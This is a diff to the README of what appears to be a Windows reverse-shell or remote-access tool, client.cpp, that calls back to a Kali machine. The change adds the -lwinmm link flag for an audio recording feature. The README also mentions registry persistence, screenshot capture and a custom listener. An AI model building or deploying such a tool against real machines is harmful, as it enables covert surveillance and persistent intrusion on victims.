@@ -23,7 +23,7 @@ serverAddr.sin_addr.s_addr = inet_addr("192.168.x.x"); // <-- Your Kali IP
 From the folder containing client.cpp, compile with MinGW:
 
 ```powershell
-g++ client.cpp -o client.exe -lws2_32 -lurlmon -lgdi32 -luser32 -ladvapi32 -static
+g++ client.cpp -o client.exe -lws2_32 -lurlmon -lgdi32 -luser32 -ladvapi32 -lwinmm -static
 ```
 
 Required libraries:
@@ -39,6 +39,8 @@ Required libraries:
 -ladvapi32: Registry APIs (rg_persist command)
 
 -static: Standalone executable with no external MinGW DLL dependencies
+
+-lwinmm: needed for record library
 
 ## 🎧 Step 3: Start the Custom Listener (Kali)
 Do not use raw nc if you plan to use screenshot (binary BMP transfer will corrupt the terminal). Use the included listener.py:
